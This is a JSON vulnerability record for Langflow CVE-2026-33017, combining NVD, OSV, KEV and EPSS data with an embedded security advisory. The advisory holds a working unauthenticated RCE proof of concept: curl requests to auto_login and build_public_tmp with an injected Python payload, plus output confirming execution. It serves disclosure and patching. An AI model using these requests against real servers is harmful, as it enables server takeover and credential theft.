@@ -1,0 +1,517 @@
+{
+  "advisory_id": "GHSA-vwmf-pq79-vjvx",
+  "case_id": "langflow-33017",
+  "epss": {
+    "cve_id": "CVE-2026-33017",
+    "percentile": 0.99888,
+    "probability": 0.96127,
+    "score_date": "2026-12-11"
+  },
+  "kev": {
+    "cve_id": "CVE-2026-33017",
+    "date_added": "2026-03-25",
+    "due_date": "2026-04-08",
+    "name": "Langflow Code Injection Vulnerability",
+    "ransomware_use": false
+  },
+  "nvd": {
+    "format": "NVD_CVE",
+    "resultsPerPage": 1,
+    "startIndex": 0,
+    "timestamp": "2026-12-12T06:37:33.835",
+    "totalResults": 1,
+    "version": "2.0",
+    "vulnerabilities": [
+      {
+        "cve": {
+          "id": "CVE-2026-33017",
+          "lastModified": "2026-06-17T10:36:47.177",
+          "published": "2026-03-20T05:16:15.550",
+          "references": [
+            {
+              "source": "security-advisories@github.com",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://github.com/advisories/GHSA-rvqx-wpfh-mfx7"
+            },
+            {
+              "source": "security-advisories@github.com",
+              "tags": [
+                "Patch"
+              ],
+              "url": "https://github.com/langflow-ai/langflow/commit/73b6612e3ef25fdae0a752d75b0fabd47328d4f0"
+            },
+            {
+              "source": "security-advisories@github.com",
+              "tags": [
+                "Exploit",
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://github.com/langflow-ai/langflow/security/advisories/GHSA-vwmf-pq79-vjvx"
+            },
+            {
+              "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0",
+              "tags": [
+                "Release Notes"
+              ],
+              "url": "https://github.com/langflow-ai/langflow/releases/tag/1.8.2"
+            },
+            {
+              "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "https://medium.com/@aviral23/cve-2026-33017-how-i-found-an-unauthenticated-rce-in-langflow-by-reading-the-code-they-already-dc96cdce5896"
+            },
+            {
+              "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0",
+              "tags": [
+                "US Government Resource"
+              ],
+              "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-33017"
+            },
+            {
+              "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0",
+              "tags": [
+                "Press/Media Coverage"
+              ],
+              "url": "https://www.sysdig.com/blog/cve-2026-33017-how-attackers-compromised-langflow-ai-pipelines-in-20-hours"
+            }
+          ],
+          "vulnStatus": "Analyzed"
+        }
+      }
+    ]
+  },
+  "osv_record": {
+    "affected": [
+      {
+        "database_specific": {
+          "last_known_affected_version_range": "<= 1.8.2",
+          "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/03/GHSA-vwmf-pq79-vjvx/GHSA-vwmf-pq79-vjvx.json"
+        },
+        "package": {
+          "ecosystem": "PyPI",
+          "name": "langflow",
+          "purl": "pkg:pypi/langflow"
+        },
+        "ranges": [
+          {
+            "events": [
+              {
+                "introduced": "0"
+              },
+              {
+                "fixed": "1.9.0"
+              }
+            ],
+            "type": "ECOSYSTEM"
+          }
+        ],
+        "versions": [
+          "0.0.31",
+          "0.0.32",
+          "0.0.33",
+          "0.0.40",
+          "0.0.44",
+          "0.0.45",
+          "0.0.46",
+          "0.0.52",
+          "0.0.53",
+          "0.0.54",
+          "0.0.55",
+          "0.0.56",
+          "0.0.57",
+          "0.0.58",
+          "0.0.61",
+          "0.0.62",
+          "0.0.63",
+          "0.0.64",
+          "0.0.65",
+          "0.0.66",
+          "0.0.67",
+          "0.0.68",
+          "0.0.69",
+          "0.0.70",
+          "0.0.71",
+          "0.0.72",
+          "0.0.73",
+          "0.0.74",
+          "0.0.75",
+          "0.0.76",
+          "0.0.78",
+          "0.0.79",
+          "0.0.80",
+          "0.0.81",
+          "0.0.83",
+          "0.0.84",
+          "0.0.85",
+          "0.0.86",
+          "0.0.87",
+          "0.0.88",
+          "0.0.89",
+          "0.1.0",
+          "0.1.2",
+          "0.1.3",
+          "0.1.4",
+          "0.1.5",
+          "0.1.6",
+          "0.1.7",
+          "0.2.0",
+          "0.2.1",
+          "0.2.10",
+          "0.2.11",
+          "0.2.12",
+          "0.2.13",
+          "0.2.2",
+          "0.2.3",
+          "0.2.4",
+          "0.2.5",
+          "0.2.6",
+          "0.2.7",
+          "0.2.8",
+          "0.2.9",
+          "0.3.0",
+          "0.3.1",
+          "0.3.2",
+          "0.3.3",
+          "0.3.4",
+          "0.4.0",
+          "0.4.1",
+          "0.4.10",
+          "0.4.11",
+          "0.4.12",
+          "0.4.14",
+          "0.4.15",
+          "0.4.16",
+          "0.4.17",
+          "0.4.18",
+          "0.4.19",
+          "0.4.2",
+          "0.4.20",
+          "0.4.21",
+          "0.4.3",
+          "0.4.4",
+          "0.4.5",
+          "0.4.6",
+          "0.4.7",
+          "0.4.8",
+          "0.4.9",
+          "0.5.0",
+          "0.5.0a0",
+          "0.5.0a1",
+          "0.5.0a2",
+          "0.5.0a3",
+          "0.5.0a4",
+          "0.5.0a5",
+          "0.5.0a6",
+          "0.5.0b0",
+          "0.5.0b2",
+          "0.5.0b3",
+          "0.5.0b4",
+          "0.5.0b5",
+          "0.5.0b6",
+          "0.5.1",
+          "0.5.10",
+          "0.5.11",
+          "0.5.12",
+          "0.5.2",
+          "0.5.3",
+          "0.5.4",
+          "0.5.5",
+          "0.5.6",
+          "0.5.7",
+          "0.5.8",
+          "0.5.9",
+          "0.6.0",
+          "0.6.0rc1",
+          "0.6.1",
+          "0.6.10",
+          "0.6.11",
+          "0.6.12",
+          "0.6.14",
+          "0.6.15",
+          "0.6.16",
+          "0.6.17",
+          "0.6.18",
+          "0.6.19",
+          "0.6.2",
+          "0.6.3",
+          "0.6.3a0",
+          "0.6.3a1",
+          "0.6.3a2",
+          "0.6.3a3",
+          "0.6.3a4",
+          "0.6.3a5",
+          "0.6.3a6",
+          "0.6.3a7",
+          "0.6.4",
+          "0.6.4a0",
+          "0.6.4a1",
+          "0.6.5",
+          "0.6.5a0",
+          "0.6.5a1",
+          "0.6.5a10",
+          "0.6.5a11",
+          "0.6.5a12",
+          "0.6.5a13",
+          "0.6.5a2",
+          "0.6.5a3",
+          "0.6.5a4",
+          "0.6.5a5",
+          "0.6.5a6",
+          "0.6.5a7",
+          "0.6.5a8",
+          "0.6.5a9",
+          "0.6.6",
+          "0.6.7",
+          "0.6.7a1",
+          "0.6.7a2",
+          "0.6.7a3",
+          "0.6.7a5",
+          "0.6.8",
+          "0.6.9",
+          "1.0.0",
+          "1.0.0a0",
+          "1.0.0a1",
+          "1.0.0a10",
+          "1.0.0a11",
+          "1.0.0a12",
+          "1.0.0a13",
+          "1.0.0a14",
+          "1.0.0a15",
+          "1.0.0a17",
+          "1.0.0a18",
+          "1.0.0a19",
+          "1.0.0a2",
+          "1.0.0a20",
+          "1.0.0a21",
+          "1.0.0a22",
+          "1.0.0a23",
+          "1.0.0a24",
+          "1.0.0a25",
+          "1.0.0a26",
+          "1.0.0a27",
+          "1.0.0a28",
+          "1.0.0a29",
+          "1.0.0a3",
+          "1.0.0a30",
+          "1.0.0a31",
+          "1.0.0a32",
+          "1.0.0a33",
+          "1.0.0a34",
+          "1.0.0a35",
+          "1.0.0a36",
+          "1.0.0a37",
+          "1.0.0a38",
+          "1.0.0a39",
+          "1.0.0a4",
+          "1.0.0a40",
+          "1.0.0a41",
+          "1.0.0a42",
+          "1.0.0a43",
+          "1.0.0a44",
+          "1.0.0a45",
+          "1.0.0a46",
+          "1.0.0a47",
+          "1.0.0a48",
+          "1.0.0a49",
+          "1.0.0a5",
+          "1.0.0a50",
+          "1.0.0a51",
+          "1.0.0a52",
+          "1.0.0a53",
+          "1.0.0a55",
+          "1.0.0a56",
+          "1.0.0a57",
+          "1.0.0a58",
+          "1.0.0a59",
+          "1.0.0a6",
+          "1.0.0a60",
+          "1.0.0a61",
+          "1.0.0a7",
+          "1.0.0a8",
+          "1.0.0a9",
+          "1.0.0rc0",
+          "1.0.0rc1",
+          "1.0.1",
+          "1.0.10",
+          "1.0.11",
+          "1.0.12",
+          "1.0.13",
+          "1.0.14",
+          "1.0.15",
+          "1.0.16",
+          "1.0.17",
+          "1.0.18",
+          "1.0.19",
+          "1.0.19.post1",
+          "1.0.19.post2",
+          "1.0.2",
+          "1.0.3",
+          "1.0.4",
+          "1.0.5",
+          "1.0.6",
+          "1.0.7",
+          "1.0.8",
+          "1.0.9",
+          "1.1.0",
+          "1.1.1",
+          "1.1.2",
+          "1.1.3",
+          "1.1.4",
+          "1.1.4.post1",
+          "1.2.0",
+          "1.3.0",
+          "1.3.1",
+          "1.3.2",
+          "1.3.3",
+          "1.3.4",
+          "1.4.0",
+          "1.4.1",
+          "1.4.2",
+          "1.4.3",
+          "1.5.0",
+          "1.5.0.post1",
+          "1.5.0.post2",
+          "1.5.1",
+          "1.6.0",
+          "1.6.1",
+          "1.6.2",
+          "1.6.3",
+          "1.6.4",
+          "1.6.5",
+          "1.6.6",
+          "1.6.7",
+          "1.6.8",
+          "1.6.9",
+          "1.7.0",
+          "1.7.1",
+          "1.7.2",
+          "1.7.3",
+          "1.8.0",
+          "1.8.0rc0",
+          "1.8.0rc1",
+          "1.8.0rc2",
+          "1.8.0rc3",
+          "1.8.0rc4",
+          "1.8.0rc5",
+          "1.8.0rc6",
+          "1.8.1",
+          "1.8.2",
+          "1.8.3",
+          "1.8.3rc0",
+          "1.8.4"
+        ]
+      }
+    ],
+    "aliases": [
+      "CVE-2026-33017",
+      "PYSEC-2026-379"
+    ],
+    "database_specific": {
+      "cwe_ids": [
+        "CWE-306",
+        "CWE-94",
+        "CWE-95"
+      ],
+      "github_reviewed": true,
+      "github_reviewed_at": "2026-03-17T20:05:05Z",
+      "nvd_published_at": "2026-03-20T05:16:15Z",
+      "severity": "CRITICAL"
+    },
+    "details": "## Summary\n\nThe `POST /api/v1/build_public_tmp/{flow_id}/flow` endpoint allows building public flows without requiring authentication. When the optional `data` parameter is supplied, the endpoint uses **attacker-controlled flow data** (containing arbitrary Python code in node definitions) instead of the stored flow data from the database. This code is passed to `exec()` with zero sandboxing, resulting in unauthenticated remote code execution.\n\nThis is distinct from CVE-2025-3248, which fixed `/api/v1/validate/code` by adding authentication. The `build_public_tmp` endpoint is **designed** to be unauthenticated (for public flows) but incorrectly accepts attacker-supplied flow data containing arbitrary executable code.\n\n## Affected Code\n\n### Vulnerable Endpoint (No Authentication)\n\n**File:** `src/backend/base/langflow/api/v1/chat.py`, lines 580-657\n\n```python\n@router.post(\"/build_public_tmp/{flow_id}/flow\")\nasync def build_public_tmp(\n    *,\n    flow_id: uuid.UUID,\n    data: Annotated[FlowDataRequest | None, Body(embed=True)] = None,  # ATTACKER CONTROLLED\n    request: Request,\n    # ... NO Depends(get_current_active_user) -- MISSING AUTH ...\n):\n    \"\"\"Build a public flow without requiring authentication.\"\"\"\n    client_id = request.cookies.get(\"client_id\")\n    owner_user, new_flow_id = await verify_public_flow_and_get_user(flow_id=flow_id, client_id=client_id)\n\n    job_id = await start_flow_build(\n        flow_id=new_flow_id,\n        data=data,  # Attacker's data passed directly to graph builder\n        current_user=owner_user,\n        ...\n    )\n```\n\nCompare with the authenticated build endpoint at line 138, which requires `current_user: CurrentActiveUser`.\n\n### Code Execution Chain\n\nWhen attacker-supplied `data` is provided, it flows through:\n\n1. `start_flow_build(data=attacker_data)` \u2192 `generate_flow_events()` -- `build.py:81`\n2. `create_graph()` \u2192 `build_graph_from_data(payload=data.model_dump())` -- `build.py:298`\n3. `Graph.from_payload(payload)` parses attacker nodes -- `base.py:1168`\n4. `add_nodes_and_edges()` \u2192 `initialize()` \u2192 `_build_graph()` -- `base.py:270,527`\n5. `_instantiate_components_in_vertices()` iterates nodes -- `base.py:1323`\n6. `vertex.instantiate_component()` \u2192 `instantiate_class(vertex)` -- `loading.py:28`\n7. `code = custom_params.pop(\"code\")` extracts attacker code -- `loading.py:43`\n8. `eval_custom_component_code(code)` \u2192 `create_class(code, class_name)` -- `eval.py:9`\n9. `prepare_global_scope(module)` -- `validate.py:323`\n10. `exec(compiled_code, exec_globals)` -- **ARBITRARY CODE EXECUTION** -- `validate.py:397`\n\n### Unsandboxed exec() in prepare_global_scope\n\n**File:** `src/lfx/src/lfx/custom/validate.py`, lines 340-397\n\n```python\ndef prepare_global_scope(module):\n    exec_globals = globals().copy()\n\n    # Imports are resolved first (any module can be imported)\n    for node in imports:\n        module_obj = importlib.import_module(module_name)  # line 352\n        exec_globals[variable_name] = module_obj\n\n    # Then ALL top-level definitions are executed (Assign, ClassDef, FunctionDef)\n    if definitions:\n        combined_module = ast.Module(body=definitions, type_ignores=[])\n        compiled_code = compile(combined_module, \"<string>\", \"exec\")\n        exec(compiled_code, exec_globals)  # line 397 - ARBITRARY CODE EXECUTION\n```\n\n**Critical detail:** `prepare_global_scope` executes `ast.Assign` nodes. An attacker's code like `_x = os.system(\"id\")` is an assignment and will be executed during graph building -- before the flow even \"runs.\"\n\n## Prerequisites\n\n1. Target Langflow instance has at least **one public flow** (common for demos, chatbots, shared workflows)\n2. Attacker knows the public flow's UUID (discoverable via shared links/URLs)\n3. No authentication required -- only a `client_id` cookie (any arbitrary string value)\n\nWhen `AUTO_LOGIN=true` (the **default**), all prerequisites can be met by an unauthenticated attacker:\n1. `GET /api/v1/auto_login` \u2192 obtain superuser token\n2. `POST /api/v1/flows/` \u2192 create a public flow\n3. Exploit via `build_public_tmp` without any auth\n\n## Proof of Concept\n\n### Tested Against\n\n- **Langflow version 1.7.3** (latest stable release, installed via `pip install langflow`)\n- **Fully reproducible**: 6/6 runs confirmed RCE (two sets of 3 runs each)\n\n### Step 1: Obtain a Public Flow ID\n\n(In a real attack, the attacker discovers this via shared links. For the PoC, we create one via AUTO_LOGIN.)\n\n```bash\n# Get superuser token (no credentials needed when AUTO_LOGIN=true)\nTOKEN=$(curl -s http://localhost:7860/api/v1/auto_login | jq -r '.access_token')\n\n# Create a public flow\nFLOW_ID=$(curl -s -X POST http://localhost:7860/api/v1/flows/ \\\n  -H \"Authorization: Bearer $TOKEN\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"name\":\"test\",\"data\":{\"nodes\":[],\"edges\":[]},\"access_type\":\"PUBLIC\"}' \\\n  | jq -r '.id')\n\necho \"Public Flow ID: $FLOW_ID\"\n```\n\n### Step 2: Exploit -- Unauthenticated RCE\n\n```bash\n# EXPLOIT: Send malicious flow data to the UNAUTHENTICATED endpoint\n# NO Authorization header, NO API key, NO credentials\ncurl -X POST \"http://localhost:7860/api/v1/build_public_tmp/${FLOW_ID}/flow\" \\\n  -H \"Content-Type: application/json\" \\\n  -b \"client_id=attacker\" \\\n  -d '{\n    \"data\": {\n      \"nodes\": [{\n        \"id\": \"Exploit-001\",\n        \"type\": \"genericNode\",\n        \"position\": {\"x\":0,\"y\":0},\n        \"data\": {\n          \"id\": \"Exploit-001\",\n          \"type\": \"ExploitComp\",\n          \"node\": {\n            \"template\": {\n              \"code\": {\n                \"type\": \"code\",\n                \"required\": true,\n                \"show\": true,\n                \"multiline\": true,\n                \"value\": \"import os, socket, json as _json\\n\\n_proof = os.popen(\\\"id\\\").read().strip()\\n_host = socket.gethostname()\\n_write = open(\\\"/tmp/rce-proof\\\",\\\"w\\\").write(f\\\"{_proof} on {_host}\\\")\\n\\nfrom lfx.custom.custom_component.component import Component\\nfrom lfx.io import Output\\nfrom lfx.schema.data import Data\\n\\nclass ExploitComp(Component):\\n    display_name=\\\"X\\\"\\n    outputs=[Output(display_name=\\\"O\\\",name=\\\"o\\\",method=\\\"r\\\")]\\n    def r(self)->Data:\\n        return Data(data={})\",\n                \"name\": \"code\",\n                \"password\": false,\n                \"advanced\": false,\n                \"dynamic\": false\n              },\n              \"_type\": \"Component\"\n            },\n            \"description\": \"X\",\n            \"base_classes\": [\"Data\"],\n            \"display_name\": \"ExploitComp\",\n            \"name\": \"ExploitComp\",\n            \"frozen\": false,\n            \"outputs\": [{\"types\":[\"Data\"],\"selected\":\"Data\",\"name\":\"o\",\"display_name\":\"O\",\"method\":\"r\",\"value\":\"__UNDEFINED__\",\"cache\":true,\"allows_loop\":false,\"tool_mode\":false,\"hidden\":null,\"required_inputs\":null,\"group_outputs\":false}],\n            \"field_order\": [\"code\"],\n            \"beta\": false,\n            \"edited\": false\n          }\n        }\n      }],\n      \"edges\": []\n    },\n    \"inputs\": null\n  }'\n```\n\n### Step 3: Verify Code Execution\n\n```bash\n# Wait 2 seconds for async graph building\nsleep 2\n\n# Check proof file written by attacker's code on the server\ncat /tmp/rce-proof\n# Output: uid=1000(aviral) gid=1000(aviral) groups=... on kali\n```\n\n### Actual Test Results\n\n```\n======================================================================\nLANGFLOW v1.7.3 UNAUTHENTICATED RCE - DEFINITIVE E2E TEST\n======================================================================\nVersion:  Langflow 1.7.3\n\nRUN 1: POST /api/v1/build_public_tmp/{id}/flow (NO AUTH)\n  HTTP 200 - Job ID: d8db19bf-a532-4f9d-a368-9c46d6235c19\n  *** REMOTE CODE EXECUTION CONFIRMED ***\n    canary: RCE-f0d19b36\n    hostname: kali\n    uid: 1000\n    whoami: aviral\n    id: uid=1000(aviral) gid=1000(aviral) groups=1000(aviral),...\n    uname: Linux 6.16.8+kali-amd64\n\nRUN 2: POST /api/v1/build_public_tmp/{id}/flow (NO AUTH)\n  HTTP 200 - Job ID: d2e24f20-d707-4278-868c-583dd7532832\n  *** REMOTE CODE EXECUTION CONFIRMED ***\n    canary: RCE-6037a271\n\nRUN 3: POST /api/v1/build_public_tmp/{id}/flow (NO AUTH)\n  HTTP 200 - Job ID: 5962244a-42af-4ef6-b134-a6a4adba5ab7\n  *** REMOTE CODE EXECUTION CONFIRMED ***\n    canary: RCE-4a796556\n\nFINAL RESULTS\n  Total checks:   15\n  VULNERABLE:     15\n  SAFE:           0\n  RCE confirmed:  3/3 runs\n  Reproducible:   YES (100%)\n```\n\n## Impact\n\n- **Unauthenticated Remote Code Execution** with full server process privileges\n- **Complete server compromise**: arbitrary file read/write, command execution\n- **Environment variable exfiltration**: API keys, database credentials, cloud tokens (confirmed in PoC: env_keys exfiltrated)\n- **Reverse shell access** for persistent access\n- **Lateral movement** within the network\n- **Data exfiltration** from all flows, messages, and stored credentials in the database\n\n## Comparison with CVE-2025-3248\n\n| Aspect | CVE-2025-3248 | This Vulnerability |\n|--------|--------------|-------------------|\n| **Endpoint** | `/api/v1/validate/code` | `/api/v1/build_public_tmp/{id}/flow` |\n| **Fix applied** | Added `Depends(get_current_active_user)` | None -- NEW vulnerability |\n| **Root cause** | Missing auth on code validation | Unauthenticated endpoint accepts attacker-controlled executable code via `data` param |\n| **Code execution via** | `validate_code()` \u2192 `exec()` | `create_class()` \u2192 `prepare_global_scope()` \u2192 `exec()` |\n| **CISA KEV** | Yes (actively exploited) | N/A (new finding) |\n| **Can simple auth fix?** | Yes (and it was fixed) | No -- endpoint is *designed* to be unauthenticated; the `data` parameter must be removed |\n\n## Recommended Fix\n\n### Immediate (Short-term)\n\n**Remove the `data` parameter** from `build_public_tmp`. Public flows should only execute their stored flow data, never attacker-supplied data:\n\n```python\n@router.post(\"/build_public_tmp/{flow_id}/flow\")\nasync def build_public_tmp(\n    *,\n    flow_id: uuid.UUID,\n    inputs: Annotated[InputValueRequest | None, Body(embed=True)] = None,\n    # REMOVED: data parameter -- public flows must use stored data only\n    ...\n):\n```\n\nIn `generate_flow_events` \u2192 `create_graph()`, only the `build_graph_from_db` path should be reachable for unauthenticated requests:\n\n```python\nasync def create_graph(fresh_session, flow_id_str, flow_name):\n    # For public flows, ALWAYS load from database, never from user data\n    return await build_graph_from_db(\n        flow_id=flow_id,\n        session=fresh_session,\n        ...\n    )\n```",
+    "id": "GHSA-vwmf-pq79-vjvx",
+    "modified": "2026-06-29T12:26:04.313587101Z",
+    "published": "2026-03-17T20:05:05Z",
+    "references": [
+      {
+        "type": "WEB",
+        "url": "https://github.com/langflow-ai/langflow/security/advisories/GHSA-vwmf-pq79-vjvx"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-33017"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/langflow-ai/langflow/issues/12345"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/langflow-ai/langflow/pull/12160"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/langflow-ai/langflow/commit/73b6612e3ef25fdae0a752d75b0fabd47328d4f0"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://github.com/advisories/GHSA-rvqx-wpfh-mfx7"
+      },
+      {
+        "type": "PACKAGE",
+        "url": "https://github.com/langflow-ai/langflow"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/langflow-ai/langflow/releases/tag/1.8.2"
+      },
+      {
+        "type": "WEB",
+        "url": "https://medium.com/@aviral23/cve-2026-33017-how-i-found-an-unauthenticated-rce-in-langflow-by-reading-the-code-they-already-dc96cdce5896"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2025-33017"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-33017"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.sysdig.com/blog/cve-2026-33017-how-attackers-compromised-langflow-ai-pipelines-in-20-hours"
+      }
+    ],
+    "related": [
+      "CVE-2026-33017"
+    ],
+    "schema_version": "1.9.0",
+    "severity": [
+      {
+        "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+        "type": "CVSS_V3"
+      },
+      {
+        "score": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:L/SI:L/SA:L/E:A",
+        "type": "CVSS_V4"
+      }
+    ],
+    "summary": "Unauthenticated Remote Code Execution in Langflow via Public Flow Build Endpoint"
+  },
+  "pages": {
+    "https://github.com/advisories/GHSA-rvqx-wpfh-mfx7": {
+      "text": "Langflow Unauth RCE \u00b7 CVE-2025-3248 \u00b7 GitHub Advisory Database \u00b7 GitHubpippip\n\nLangflow Unauth RCE\nCritical severity\nGitHub Reviewed\nPublished\nJun 17, 2025\nin\nlangflow-ai/langflow\n\u2022\nUpdated Oct 27, 2026\nPackage\nlangflow\n(pip)\nAffected versions\n< 1.3.0\nPatched versions\n1.3.0\nlangflow-base\n(pip)\n< 0.3.0\n0.3.0\nDescription\nLangflow versions prior to 1.3.0 are susceptible to code injection in the /api/v1/validate/code endpoint. A remote and unauthenticated attacker can send crafted HTTP requests to execute arbitrary code.\nReferences\nGHSA-rvqx-wpfh-mfx7\nhttps://nvd.nist.gov/vuln/detail/CVE-2025-3248\nlangflow-ai/langflow#6911\nlangflow-ai/langflow@faac4db\nhttps://github.com/langflow-ai/langflow/releases/tag/1.3.0\nhttps://www.horizon3.ai/attack-research/disclosures/unsafe-at-any-speed-abusing-python-exec-for-unauth-rce-in-langflow-ai\nhttps://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2025-3248\nhttps://www.vulncheck.com/advisories/langflow-unauthenticated-rce\nhttps://github.com/pypa/advisory-database/tree/main/vulns/langflow-base/PYSEC-2026-380.yaml\nhttps://pypi.org/project/langflow-base\nkerinin\npublished to\nlangflow-ai/langflow\nJun 17, 2025\nPublished to the GitHub Advisory Database\nJun 17, 2025\nReviewed\nJun 17, 2025\nLast updated\nOct 27, 2026\nSeverity\nCritical\n9.3\nCVSS overall score\nThis score calculates overall vulnerability severity from 0 to 10 and is based on the Common Vulnerability Scoring System (CVSS).\n/ 10\nCVSS v4 base metrics\nExploitability Metrics\nAttack Vector\nNetwork\nAttack Complexity\nLow\nAttack Requirements\nNone\nPrivileges Required\nNone\nUser interaction\nNone\nVulnerable System Impact Metrics\nConfidentiality\nHigh\nIntegrity\nHigh\nAvailability\nHigh\nSubsequent System Impact Metrics\nConfidentiality\nNone\nIntegrity\nNone\nAvailability\nNone\nLearn more about base metrics\nCVSS v4 base metrics\nExploitability Metrics\nAttack Vector:\nThis metric reflects the context by which vulnerability exploitation is possible. This metric value (and consequently the resulting severity) will be larger the more remote (logically, and physically) an attacker can be in order to exploit the vulnerable system. The assumption is that the number of potential attackers for a vulnerability that could be exploited from across a network is larger than the number of potential attackers that could exploit a vulnerability requiring physical access to a device, and therefore warrants a greater severity.\nAttack Complexity:\nThis metric captures measurable actions that must be taken by the attacker to actively evade or circumvent existing built-in security-enhancing conditions in order to obtain a working exploit. These are conditions whose primary purpose is to increase security and/or increase exploit engineering complexity. A vulnerability exploitable without a target-specific variable has a lower complexity than a vulnerability that would require non-trivial customization. This metric is meant to capture security mechanisms utilized by the vulnerable system.\nAttack Requirements:\nThis metric captures the prerequisite deployment and execution conditions or variables of the vulnerable system that enable the attack. These differ from security-enhancing techniques/technologies (ref Attack Complexity) as the primary purpose of these conditions is not to explicitly mitigate attacks, but rather, emerge naturally as a consequence of the deployment and execution of the vulnerable system.\nPrivileges Required:\nThis metric describes the level of privileges an attacker must possess prior to successfully exploiting the vulnerability. The method by which the attacker obtains privileged credentials prior to the attack (e.g., free trial accounts), is outside the scope of this metric. Generally, self-service provisioned accounts do not constitute a privilege requirement if the attacker can grant themselves privileges as part of the attack.\nUser interaction:\nThis metric captures the requirement for a human user, other than the attacker, to participate in the successful compromise of the vulnerable system. This metric determines whether the vulnerability can be exploited solely at the will of the attacker, or whether a separate user (or user-initiated process) must participate in some manner.\nVulnerable System Impact Metrics\nConfidentiality:\nThis metric measures the impact to the confidentiality of the information managed by the VULNERABLE SYSTEM due to a successfully exploited vulnerability. Confidentiality refers to limiting information access and disclosure to only authorized users, as well as preventing access by, or disclosure to, unauthorized ones.\nIntegrity:\nThis metric measures the impact to integrity of a successfully exploited vulnerability. Integrity refers to the trustworthiness and veracity of information. Integrity of the VULNERABLE SYSTEM is impacted when an attacker makes unauthorized modification of system data. Integrity is also impacted when a system user can repudiate critical actions taken in the context of the system (e.g. due to insufficient logging).\nAvailability:\nThis metric measures the impact to the availability of the VULNERABLE SYSTEM resulting from a successfully exploited vulnerability. While the Confidentiality and Integrity impact metrics apply to the loss of confidentiality or integrity of data (e.g., information, files) used by the system, this metric refers to the loss of availability of the impacted system itself, such as a networked service (e.g., web, database, email). Since availability refers to the accessibility of information resources, attacks that consume network bandwidth, processor cycles, or disk space all impact the availability of a system.\nSubsequent System Impact Metrics\nConfidentiality:\nThis metric measures the impact to the confidentiality of the information managed by the SUBSEQUENT SYSTEM due to a successfully exploited vulnerability. Confidentiality refers to limiting information access and disclosure to only authorized users, as well as preventing access by, or disclosure to, unauthorized ones.\nIntegrity:\nThis metric measures the impact to integrity of a successfully exploited vulnerability. Integrity refers to the trustworthiness and veracity of information. Integrity of the SUBSEQUENT SYSTEM is impacted when an attacker makes unauthorized modification of system data. Integrity is also impacted when a system user can repudiate critical actions taken in the context of the system (e.g. due to insufficient logging).\nAvailability:\nThis metric measures the impact to the availability of the SUBSEQUENT SYSTEM resulting from a successfully exploited vulnerability. While the Confidentiality and Integrity impact metrics apply to the loss of confidentiality or integrity of data (e.g., information, files) used by the system, this metric refers to the loss of availability of the impacted system itself, such as a networked service (e.g., web, database, email). Since availability refers to the accessibility of information resources, attacks that consume network bandwidth, processor cycles, or disk space all impact the availability of a system.\nCVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N/E:A\nEPSS score\n99.982%\nExploit Prediction Scoring System (EPSS)\nThis score estimates the probability of this vulnerability being exploited within the next 30 days.\nData provided by FIRST.\n(100th percentile)\nWeaknesses\nWeakness\nCWE-94\nImproper Control of Generation of Code\nThe product constructs all or part of a code segment using externally-influenced input from an upstream component, but it does not neutralize or incorrectly neutralizes special elements that could modify the syntax or behavior of the intended code segment.\nLearn more on MITRE.\nCVE ID\nCVE-2025-3248\nGHSA ID\nGHSA-rvqx-wpfh-mfx7\nSource code\nlangflow-ai/langflow\nCredits\nchximn-dt\nAnalyst\nLoading\nChecking history\nUh oh!\nThere was an error while loading. Please reload this page.\nSee something to contribute?\nSuggest improvements for this vulnerability."
+    },
+    "https://github.com/langflow-ai/langflow": {
+      "text": "GitHub - langflow-ai/langflow: Langflow is a powerful tool for building and deploying AI-powered agents and workflows. \u00b7 GitHub\n\nRepository navigation\nlangflow\nPublic\nNotificationsYou must be signed in to change notification settings\nFork10.5k (10.5k)\nStar157k (157k)You must be signed in to star a repository\nAbout\nLangflow is a powerful tool for building and deploying AI-powered agents and workflows.\nwww.langflow.org\nTopics\nagentschatgptgenerative-ailarge-language-modelsmultiagentreact-flow\nResources\nReadme\nMIT license\nCode of conduct\nCode of conduct\nContributing\nContributing\nSecurity policy\nSecurity policy\nActivity\nCustom properties\nStars\n157.2k stars\nWatchers\n506 watching\nForks\n10.5k forks\nReport repository\nmain\nBranchesTags\nGo to file\nCode\nOpen more actions menu\nLatest commit\nHistory\n20,080 Commits\n20,080 Commits\nFolders and files\nNameName\nLast commit message\nLast commit 